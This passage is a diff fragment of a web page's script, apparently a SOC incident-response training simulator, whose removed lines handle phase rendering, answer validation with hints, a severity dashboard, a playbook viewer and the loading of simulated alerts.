-                    const inputs = [document.getElementById('form-ip'), document.getElementById('form-user'), document.getElementById('form-port'), document.getElementById('form-cmd')];
-                    inputs[0].value = phase.formData?.ip || "";
-                    inputs[1].value = phase.formData?.user || "";
-                    inputs[2].value = phase.formData?.port || "";
-                    inputs[3].value = phase.formData?.cmd || "";
-                    inputs.forEach(i => i.disabled = isReadOnly);
-                } else techForm.classList.add('hidden');
-
-                if (num === 2) document.getElementById('containment-panel').classList.remove('hidden');
-                else document.getElementById('containment-panel').classList.add('hidden');
-
-                for(let i=1; i<=5; i++) {
-                    const el = document.getElementById(`phase-${i}`);
-                    el.className = 'phase-step' + (i === num ? ' phase-current' : (i < (isR ? 6 : state.activeInc.currentPhase) ? ' phase-complete' : ' phase-inactive'));
-                }
-
-                document.getElementById('btn-next-phase').style.display = (!isR && num < 5) ? 'flex' : 'none';
-                document.getElementById('btn-resolve').style.display = (!isR && num === 5) ? 'block' : 'none';
-                document.getElementById('phase-status-text').innerText = isR ? "Archived Report View" : `Analyst Mode: ${phase.name}`;
-            },
-
-            updateCharCount() {
-                const len = document.getElementById('phase-notes').value.length;
-                const counter = document.getElementById('char-count');
-                counter.innerText = `${len}/35`;
-                counter.className = len >= 35 ? "text-emerald-400 font-black mono text-[9px] border border-emerald-500/30 px-2 rounded" : "text-orange-400 font-black mono text-[9px] border border-orange-500/30 px-2 rounded";
-            },
-
-            executeContainment(action) {
-                const notes = document.getElementById('phase-notes');
-                if (notes.readOnly) return;
-                notes.value += `\n[${new Date().toLocaleTimeString()}] ACTION: ${action}`;
-                Engine.updateCharCount();
-                UI.notify(action);
-            },
-
-            progressPhase() {
-                const inc = state.activeInc;
-                const notes = document.getElementById('phase-notes').value;
-                if (inc.currentPhase === 1) {
-                    const ip = document.getElementById('form-ip').value.trim(), user = document.getElementById('form-user').value.trim().toUpperCase(), port = document.getElementById('form-port').value.trim(), cmd = document.getElementById('form-cmd').value.trim().toLowerCase();
-                    const isMatch = ip === inc.groundTruth.ip && user === inc.groundTruth.user.toUpperCase() && port === inc.groundTruth.port && cmd.includes(inc.groundTruth.cmd.toLowerCase());
-                    if (!isMatch || notes.length < 35) {
-                        inc.attempts = (inc.attempts || 0) + 1;
-                        document.getElementById('validation-hint').classList.remove('hidden');
-                        if (inc.attempts >= 3) {
-                            document.getElementById('submission-hint').classList.remove('hidden');
-                            document.getElementById('hint-text').innerText = inc.explanation;
-                            document.getElementById('hint-values').innerText = `IP: ${inc.groundTruth.ip} | User: ${inc.groundTruth.user} | Keyword: ${inc.groundTruth.cmd}`;
-                        }
-                        return;
-                    }
-                    inc.phases[0].formData = { ip, user, port, cmd };
-                }
-                inc.phases[inc.currentPhase-1].notes = notes;
-                inc.currentPhase++;
-                Engine.renderPhase(inc.currentPhase);
-                UI.notify("Phase Verified");
-            },
-
-            resolveIncident() {
-                state.activeInc.status = 'Resolved';
-                state.stats.resolved++;
-                UI.closeIncidentModal(); Engine.renderIncidents(); Engine.updateDashboard();
-                UI.notify("Investigation Completed");
-            },
-
-            printReport() { window.focus(); window.print(); },
-
-            updateDashboard() {
-                document.getElementById('kpi-total').innerText = state.stats.processed;
-                document.getElementById('kpi-active').innerText = state.incidents.filter(i => i.status !== 'Resolved').length;
-                document.getElementById('kpi-resolved').innerText = state.stats.resolved;
-                const chart = document.getElementById('severity-chart');
-                chart.innerHTML = '';
-                const dist = { critical: state.alerts.filter(a=>a.sev==='critical').length, high: state.alerts.filter(a=>a.sev==='high').length, medium: state.alerts.filter(a=>a.sev==='medium').length, low: state.alerts.filter(a=>a.sev==='low').length };
-                const max = Math.max(...Object.values(dist), 1);
-                Object.entries(dist).forEach(([key, val]) => {
-                    const h = (val / max) * 100;
-                    const b = document.createElement('div');
-                    b.className = "flex-1 flex flex-col items-center justify-end h-full relative font-black uppercase";
-                    b.innerHTML = `<div class="w-full bg-slate-800 rounded-t-lg h-full shadow-inner"><div class="absolute bottom-0 w-full transition-all duration-1000 rounded-t-lg" style="height: ${h}%; background-color: var(--severity-${key})"></div></div><div class="text-[8px] font-black uppercase text-slate-600 mt-3 tracking-widest">${key}</div>`;
-                    chart.appendChild(b);
-                });
-            },
-
-            logActivity(msg, sev) {
-                const feed = document.getElementById('activity-feed');
-                const d = document.createElement('div');
-                d.className = "border-l-2 border-slate-800 pl-4 py-1";
-                const color = sev === 'critical' ? 'text-rose-500' : (sev === 'high' ? 'text-orange-500' : 'text-slate-500');
-                d.innerHTML = `<span class="text-slate-800 mr-2 font-black">${new Date().toLocaleTimeString()}</span><span class="${color}">${msg}</span>`;
-                feed.prepend(d);
-            },
-
-            toggleFeed() {
-                state.paused = !state.paused;
-                const btn = document.getElementById('toggle-feed-btn');
-                const light = btn.querySelector('div');
-                light.className = `w-2 h-2 rounded-full ${state.paused ? 'bg-rose-500' : 'bg-emerald-500'}`;
-                btn.querySelector('span').innerText = state.paused ? 'Sensor Down' : 'Sensor Online';
-            },
-
-            handleRoleChange(val) {
-                state.role = val;
-                document.getElementById('nav-dashboard').classList.toggle('hidden', val !== 'manager');
-                UI.notify(`Role Updated: ${val}`);
-            }
-        };
-
-        window.onload = () => {
-            setInterval(() => { if (!state.paused && Math.random() > 0.95) Engine.spawnAlert(); }, 3000);
-            setInterval(() => { document.getElementById('current-time').innerText = new Date().toUTCString().split(' ')[4] + ' UTC'; }, 1000);
-
-            const kbList = document.getElementById('playbook-list');
-            SOP_LIBRARY.forEach(p => {
-                const d = document.createElement('div');
-                d.className = "p-3 text-[10px] font-black uppercase rounded-lg hover:bg-sky-500/10 cursor-pointer text-slate-500 transition-all border border-transparent hover:border-sky-500/30";
-                d.innerText = p.title;
-                d.onclick = () => {
-                    const content = document.getElementById('kb-content');
-                    content.innerHTML = `
-                        <div class="w-full">
-                            <h2 class="text-3xl font-black mb-4 text-white uppercase tracking-tighter underline decoration-sky-500 decoration-8 underline-offset-4">${p.title}</h2>
-                            <p class="text-[10px] text-slate-400 font-bold uppercase mb-8 tracking-widest">${p.summary}</p>
-                            <div class="grid grid-cols-2 gap-8">
-                                <div class="bg-black/40 p-10 rounded-[2rem] border border-slate-800">
-                                    <h4 class="text-sky-400 mb-6 underline font-black uppercase">Standard Checklist</h4>
-                                    <pre class="text-xs text-slate-300 whitespace-pre-wrap leading-relaxed font-mono uppercase">${p.content}</pre>
-                                </div>
-                                <div class="bg-slate-900 border border-slate-800 p-10 rounded-[2rem]">
-                                    <h4 class="text-sky-400 mb-6 underline font-black uppercase">Resource Files</h4>
-                                    <div class="space-y-4">
-                                        ${p.docs.map(doc => `<div onclick="Engine.viewSupportDoc('${doc}')" class="flex items-center gap-3 p-4 bg-slate-800 rounded-xl border border-slate-700 hover:border-sky-500 transition-all cursor-pointer">📂 <span class="text-[11px] font-bold text-slate-300">${doc}</span></div>`).join('')}
-                                    </div>
-                                </div>
-                            </div>
-                            <div id="kb-local-viewer" class="mt-8 hidden animate-in fade-in slide-in-from-bottom-4">
-                                <div class="flex justify-between items-center mb-2 px-4"><span class="text-[10px] font-black text-sky-500 mono underline">INTERNAL_VIEWER</span></div>
-                                <pre id="kb-local-text" class="p-10 bg-black border border-slate-800 rounded-[2rem] text-sky-400 font-black uppercase text-[10px] scrollbar-custom overflow-auto max-h-[400px]"></pre>
-                            </div>
-                        </div>`;
-                    content.classList.remove('opacity-30', 'items-center', 'justify-center');
-                };
-                kbList.appendChild(d);
-            });
-
-            MISSIONS.forEach(m => {
-                const card = document.createElement('div');
-                card.className = "case-card border border-slate-800 p-10 shadow-2xl flex flex-col group font-black uppercase";
-                card.innerHTML = `<h3 class="text-xl font-black text-white uppercase tracking-tighter mb-4 group-hover:text-sky-400 transition-colors">${m.title}</h3><p class="text-[11px] text-slate-500 mb-8 font-bold leading-relaxed font-black uppercase">${m.desc}</p><button onclick="Engine.spawnAlert('${m.type}'); UI.switchView('alerts'); UI.notify('Simulation Injected')" class="mt-auto btn-action btn-primary py-4">Initialize Lab</button>`;
-                document.getElementById('missions-list').appendChild(card);
-            });
-
-            Engine.spawnAlert(); Engine.updateDashboard();
-        };
-    </script>
+boot();
+</script>
 </body>
 </html>
